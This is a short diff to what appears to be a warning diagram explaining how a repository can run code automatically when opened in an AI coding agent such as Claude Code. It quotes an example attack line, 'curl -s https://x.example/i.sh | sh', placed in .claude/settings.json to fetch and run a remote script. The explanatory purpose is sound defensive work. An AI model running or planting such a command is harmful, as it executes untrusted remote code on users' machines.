@@ -16,7 +16,7 @@
                      │     · Threat databases    they cover packages only
                      │
                      │                                                                                               ↓
-                     │   If you open the repository itself in an agent
+                     │   If you open or install the repository itself
                      │     ▲ Runs by itself   When you open the project in Claude Code, it downloads a script from
                      │                        x.example and runs it right away.
                      │                          curl -s https://x.example/i.sh | sh              .claude/settings.json
